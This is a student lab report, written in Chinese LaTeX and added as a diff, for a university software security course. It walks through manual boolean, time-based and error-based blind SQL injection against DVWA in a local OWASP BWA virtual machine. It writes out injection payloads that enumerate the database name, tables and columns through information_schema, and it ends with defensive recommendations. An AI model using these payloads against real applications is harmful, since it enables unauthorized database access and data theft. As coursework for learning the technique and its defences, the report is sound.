@@ -1,0 +1,359 @@
+\documentclass[a4paper]{article}
+\usepackage{yibin}
+
+\begin{document}
+
+\renewcommand{\contentsname}{目\ 录}
+\renewcommand{\appendixname}{附录}
+\newcommand{\appendixpagename}{附录}
+\renewcommand{\refname}{参考文献}
+\renewcommand{\figurename}{图}
+\renewcommand{\tablename}{表}
+\renewcommand{\today}{\number\year 年 \number\month 月 \number\day 日}
+
+\newcommand{\labfig}[3][0.86\textwidth]{
+    \begin{figure}[H]
+        \centering
+        \includegraphics[width=#1]{#2}
+        \caption{#3}
+    \end{figure}
+}
+
+% 封面
+
+\begin{titlepage}
+    \begin{center}
+    \includegraphics[width=0.8\textwidth]{images/NKU.png}\\[1cm]
+    \textsc{\Huge \kaishu{\textbf{南\ \ \ \ \ \ 开\ \ \ \ \ \ 大\ \ \ \ \ \ 学}} }\\[0.9cm]
+    \textsc{\huge \kaishu{\textbf{密码与网络空间安全学院}}}\\[0.5cm]
+    \textsc{\Large \textbf{《软件安全》实验报告}}\\[0.8cm]
+    \HRule \\[0.9cm]
+    { \LARGE \bfseries SQL盲注}\\[0.4cm]
+    \HRule \\[2.0cm]
+    \centering
+    \textsc{\LARGE \kaishu{姓名\ :\ 彭亚滨}}\\[0.5cm]
+    \textsc{\LARGE \kaishu{年级\ :\ 2024级}}\\[0.5cm]
+    \textsc{\LARGE \kaishu{专业\ :\ 信息安全}}\\[0.5cm]
+    \textsc{\LARGE \kaishu{指导教师\ :\ 李想}}\\[0.5cm]
+    \vfill
+    {\Large \today}
+    \end{center}
+\end{titlepage}
+
+\begin{center}
+\tableofcontents\label{c}
+\end{center}
+\newpage
+
+
+\section{实验要求}
+
+基于 DVWA 中的 SQL Injection(Blind) 案例，实施手工 SQL 盲注，并结合课本内容撰写实验报告。
+
+
+\section{实验过程}
+
+\subsection{实验目标与环境配置}
+
+本实验在 DVWA（Damn Vulnerable Web Application）环境中对 SQL Injection(Blind) 模块进行手工盲注，先验证目标参数是否存在字符型注入点，再通过布尔型、时间型等方式猜解数据库名、数据表和字段信息。
+
+\subsubsection{部署 OWASP BWA / DVWA 环境}
+
+实验首先需要下载 OWASP 测试平台（OWASP Broken Web Applications）。将其导入 VMware 后启动虚拟机，初次登录时可以使用：
+
+\begin{maccode}[代码]{text}
+username: root
+password: owaspbwa
+\end{maccode}
+
+登录成功后，通过系统提示或 \texttt{ifconfig} 查看虚拟机提供的访问地址。本次环境中虚拟机给出的访问地址为：
+
+\begin{maccode}[代码]{text}
+http://192.168.64.8/
+\end{maccode}
+
+\labfig[0.88\textwidth]{images/inserted/vm-console-ip.png}{OWASP BWA 虚拟机启动后显示访问地址与登录信息}
+
+随后在宿主机浏览器中访问对应地址，即可进入 OWASP Broken Web Applications 测试平台主页。
+
+\labfig[0.95\textwidth]{images/inserted/owaspbwa-home.png}{浏览器访问 OWASP BWA 测试平台首页}
+
+\subsubsection{进入 DVWA 并设置安全级别}
+
+在 OWASP 平台中选择 \texttt{Damn Vulnerable Web Application}，使用默认账号密码登录：
+
+\begin{maccode}[代码]{text}
+username: admin
+password: admin
+\end{maccode}
+
+登录后，进入左侧的 \texttt{DVWA Security} 页面，将安全级别设置为 \texttt{low}。安全级别较高时，输入会被转义或过滤，注入语句无法正常执行。
+
+\labfig[0.95\textwidth]{images/inserted/dvwa-security-low.png}{DVWA Security 页面中安全级别为 low}
+
+完成设置后，在左侧导航中点击 \texttt{SQL Injection (Blind)}，即可进入本次实验的目标页面。
+
+
+\subsection{实验中用到的常见 SQL 函数}
+
+手工盲注的核心是把未知信息转化为可以判断真假的 SQL 条件。实验过程中主要用到以下函数。
+
+\subsubsection{\texttt{substr()}}
+
+该函数用于截取字符串的指定部分：
+
+\begin{maccode}[代码]{sql}
+substr(string, start_position, [length])
+\end{maccode}
+
+例如可以使用 \texttt{substr(database(),1,1)} 读取当前数据库名的第一个字符。
+
+\subsubsection{\texttt{length()}}
+
+该函数用于获取字符串长度：
+
+\begin{maccode}[代码]{sql}
+length(database())
+\end{maccode}
+
+在逐字符枚举前，通常先用它猜解数据库名、表名或字段名的长度。
+
+\subsubsection{\texttt{ascii()}}
+
+该函数用于获取字符的 ASCII 码：
+
+\begin{maccode}[代码]{sql}
+ascii('A')
+\end{maccode}
+
+结合二分法，可以通过“大于 / 小于 / 等于”的判断快速缩小字符范围。
+
+\subsubsection{\texttt{if()}}
+
+该函数用于条件判断：
+
+\begin{maccode}[代码]{sql}
+if(expr1, expr2, expr3)
+\end{maccode}
+
+在时间盲注中，可以配合 \texttt{sleep()} 根据条件真假制造响应时间差。
+
+\subsubsection{\texttt{sleep()}}
+
+该函数用于让数据库暂停若干秒：
+
+\begin{maccode}[代码]{sql}
+sleep(5)
+\end{maccode}
+
+如果页面响应明显延迟，就说明触发了相应的 SQL 分支。
+
+
+\subsection{基于布尔的 SQL 盲注}
+
+\subsubsection{判断是否存在注入点}
+
+盲注页面不会直接回显查询结果，但会通过``存在 / 不存在''这类页面差异给出真假反馈。首先使用永真条件测试：
+
+\begin{maccode}[代码]{sql}
+1' and 1=1 #
+\end{maccode}
+
+这里的单引号用于闭合原查询中的字符串，\texttt{\#} 用于注释掉后续残留的引号或 SQL 片段。页面仍然返回 admin 用户信息，说明附加条件被拼接进 SQL 后仍可执行。
+
+\labfig[0.62\textwidth]{images/inserted/blind-true-and.png}{输入 \texttt{1' and 1=1 \#} 后页面返回存在}
+
+截图 \ref{fig:false-test-note} 中的单引号测试也说明输入会被当作 SQL 字符串的一部分处理。由于本地截图未保留永假条件 \texttt{1' and 1=2 \#} 的页面结果，这里不将它作为截图证据；实验判断仍采用永真、永假两类条件对照完成。
+
+\begin{figure}[H]
+    \centering
+    \includegraphics[width=0.62\textwidth]{images/inserted/single-quote-test.png}
+    \caption{单引号输入被带入 User ID 回显}
+    \label{fig:false-test-note}
+\end{figure}
+
+当输入 \texttt{1' and 1=2 \#} 时页面不返回用户信息，而永真条件可以返回用户信息，由此可以判断目标参数存在 SQL 注入。由于注入语句需要使用单引号闭合原参数，因此该位置属于字符型 SQL 盲注。
+
+\subsubsection{猜解数据库名长度}
+
+确认存在注入后，首先猜当前数据库名长度。输入：
+
+\begin{maccode}[代码]{sql}
+1' and length(database())=1 #
+\end{maccode}
+
+如果页面不返回用户信息，则说明长度不是 1，继续尝试 2、3、4 等值。
+
+\labfig[0.62\textwidth]{images/inserted/db-length-one-input.png}{准备测试当前数据库名长度是否为 1}
+
+实验中当输入：
+
+\begin{maccode}[代码]{sql}
+1' and length(database())=4 #
+\end{maccode}
+
+时页面显示存在，说明当前数据库名长度为 4。
+
+\labfig[0.62\textwidth]{images/inserted/db-length-four.png}{通过 \texttt{length(database())=4} 判断数据库名长度为 4}
+
+\subsubsection{猜解数据库名具体字符}
+
+接下来逐位猜解数据库名。以第一个字符为例，可以先判断其 ASCII 范围：
+
+\begin{maccode}[代码]{sql}
+1' and ascii(substr(database(),1,1)) > 97 #
+\end{maccode}
+
+页面显示存在，说明第一个字符的 ASCII 码大于 97。
+
+\labfig[0.62\textwidth]{images/inserted/db-ascii-gt97.png}{判断数据库名第一个字符 ASCII 码大于 97}
+
+然后继续利用二分法缩小范围，例如依次测试：
+
+\begin{maccode}[代码]{sql}
+1' and ascii(substr(database(),1,1)) < 122 #
+1' and ascii(substr(database(),1,1)) < 109 #
+1' and ascii(substr(database(),1,1)) < 103 #
+1' and ascii(substr(database(),1,1)) < 100 #
+\end{maccode}
+
+通过``存在 / 不存在''的反馈不断缩小范围，最终可以确定第一个字符的 ASCII 值为 100，也就是字母 \texttt{d}。
+
+\labfig[0.62\textwidth]{images/inserted/db-ascii-eq100.png}{验证数据库名第一个字符 ASCII 值为 100}
+
+继续重复这一过程，可以依次得到后续字符 \texttt{v}、\texttt{w}、\texttt{a}，最终确定数据库名为：
+
+\begin{maccode}[代码]{text}
+dvwa
+\end{maccode}
+
+
+\subsection{猜解数据库中的表名}
+
+\subsubsection{猜解表数量}
+
+下一步是枚举当前数据库中的表。首先猜表数量：
+
+\begin{maccode}[代码]{sql}
+1' and (select count(table_name) from information_schema.tables where table_schema=database())=1 #
+\end{maccode}
+
+若显示不存在，则继续尝试其他数字。实验中当测试为 2 时显示存在，说明当前数据库中有两张表。
+
+\labfig[0.95\textwidth]{images/inserted/table-count-two.png}{通过 \texttt{count(table\_name)=2} 判断当前数据库有两张表}
+
+\subsubsection{猜解表名}
+
+接着按与数据库名相同的方法，先猜第一张表名长度：
+
+\begin{maccode}[代码]{sql}
+1' and length(substr((select table_name from information_schema.tables where table_schema=database() limit 0,1),1))=9 #
+\end{maccode}
+
+页面显示存在，说明第一张表长度为 9。
+
+\labfig[0.95\textwidth]{images/inserted/table-length-nine.png}{判断第一张表名长度为 9}
+
+再逐字符结合 \texttt{ascii()} 和 \texttt{substr()} 猜解，最终得到第一张表名为：
+
+\begin{maccode}[代码]{text}
+guestbook
+\end{maccode}
+
+同理，第二张表最终可以猜出为：
+
+\begin{maccode}[代码]{text}
+users
+\end{maccode}
+
+因此当前数据库中主要包含 \texttt{guestbook} 和 \texttt{users} 两张表。
+
+
+\subsection{猜解字段名与更多信息}
+
+继续对表结构进行枚举时，可以用类似方法猜字段数量：
+
+\begin{maccode}[代码]{sql}
+1' and (select count(column_name) from information_schema.columns where table_name='users') = 6 #
+\end{maccode}
+
+页面显示存在，说明 \texttt{users} 表共有 6 个字段。
+
+\labfig[0.95\textwidth]{images/inserted/users-column-count-six.png}{判断 \texttt{users} 表字段数量为 6}
+
+接着可以继续猜解字段名长度，例如：
+
+\begin{maccode}[代码]{sql}
+1' and length(substr((select column_name from information_schema.columns where table_name='users' limit 0,1),1)) = 7 #
+\end{maccode}
+
+截图结果显示条件成立，说明 \texttt{users} 表中第一个字段名长度为 7。
+
+\labfig[0.95\textwidth]{images/inserted/users-column-length-seven.png}{判断 \texttt{users} 表第一个字段名长度为 7}
+
+之后再使用前面相同的二分法思路，一位一位还原字段名。虽然过程较繁琐，但技术路线与前面猜数据库名和表名完全一致：先猜长度，再猜字符 ASCII，最后逐位还原。按照 DVWA 默认数据库结构，\texttt{users} 表通常包含 \texttt{user\_id}、\texttt{first\_name}、\texttt{last\_name}、\texttt{user}、\texttt{password}、\texttt{avatar} 等字段；手工盲注可以逐步验证这些字段名。
+
+
+\subsection{基于时间的 SQL 盲注}
+
+除了布尔盲注外，还可以利用页面响应时间作为反馈来判断条件是否成立。例如直接输入：
+
+\begin{maccode}[代码]{sql}
+1' and sleep(5) #
+\end{maccode}
+
+如果浏览器明显延迟约 5 秒，说明后面的注入语句被成功执行。
+
+进一步可以将判断条件与 \texttt{if()} 结合，例如：
+
+\begin{maccode}[代码]{sql}
+1' and if(length(database())=4, sleep(5), 1) #
+\end{maccode}
+
+如果条件 \texttt{length(database())=4} 成立，就会执行 \texttt{sleep(5)}，页面延迟；如果条件不成立，则不会明显延迟。这样就能利用``时间差''代替布尔页面差异进行盲注。
+
+本次截图中使用了第一个字符 ASCII 值的时间盲注形式：
+
+\begin{maccode}[代码]{sql}
+1' and if(ascii(substr(database(),1,1)) < 97, sleep(5), 1) #
+\end{maccode}
+
+由于数据库名第一个字符为 \texttt{d}，其 ASCII 值为 100，条件 \texttt{<97} 为假，所以页面不应出现明显延迟，并正常返回用户信息。这与前面布尔盲注得到的结果一致。
+
+\labfig[0.72\textwidth]{images/inserted/time-blind-ascii-lt97.png}{利用 \texttt{if()} 和 \texttt{sleep()} 进行时间盲注判断}
+
+同理，也可以把前面所有基于布尔的猜测过程改写为时间盲注形式，例如判断字符 ASCII 范围、枚举表名和字段名等。
+
+
+\subsection{基于报错的注入尝试}
+
+在实验最后，还可以尝试利用报错信息直接输出数据库内容。例如使用：
+
+\begin{maccode}[代码]{sql}
+1' and updatexml(1,concat(0x7e,(select database()),0x7e),1) --+ #
+\end{maccode}
+
+这类语句的思路是借助 \texttt{updatexml()} 在报错时把查询结果拼接进错误信息中，从而无需逐字符猜解。不过 DVWA / PHP 默认关闭了错误信息显示，即使语句执行，前端也看不到报错内容。本次实验未能通过报错注入直接打印出数据库名。
+
+报错注入能不能用，取决于 PHP 的 \texttt{display\_errors} 配置和 Web 应用的错误处理逻辑，不单是数据库层面的事。实际部署中关闭错误回显确实能挡住这类攻击，但根本防护还是参数化查询。
+
+
+\section{实验总结}
+
+本次实验在 DVWA 环境中完成了手工 SQL 盲注的复现。先验证了目标参数存在字符型注入点，再通过布尔型盲注逐步猜出数据库名、表数量、表名和字段信息；同时尝试了时间型盲注，验证了用响应延迟判断条件真假的可行性。
+
+手工盲注的思路说白了就是把``想知道的信息''改成一个真假条件，靠页面返回或延迟来判断猜得对不对。过程繁琐，但大量重复操作反而让人对原理理解更深——每一步都是同一个模式：构造条件、观察响应、缩小范围。
+
+防护方面，最有效的是参数化查询，杜绝用户输入直接拼接 SQL。此外还要控制错误信息回显、对输入做校验、给数据库账户最小权限。
+
+
+\section{心得体会}
+
+以前对盲注的理解停留在``看不到结果就猜''这个层面，这次动手做完才搞清楚具体怎么操作：先确认注入点存在，再用真假反馈逐步缩小范围，最后还原出数据库结构。
+
+收获最大的是学会了把数据库信息转化成可测试的布尔条件。数据库名长度是不是 4、某个字符的 ASCII 值是不是大于 100、表的数量是不是 2——这些问题都能用一条 SQL 表达式写出来，再看页面响应来验证。想通这一点之后，盲注就不再是漫无目的地试，而是有章法的推理。
+
+另外，时间盲注和报错注入的尝试让我意识到，攻击者能利用的信道不止页面回显一种。响应时间、错误信息同样能泄露数据库信息。做开发的时候，光靠关闭错误显示不够，参数化查询才是根本。
+
+
+\end{document}
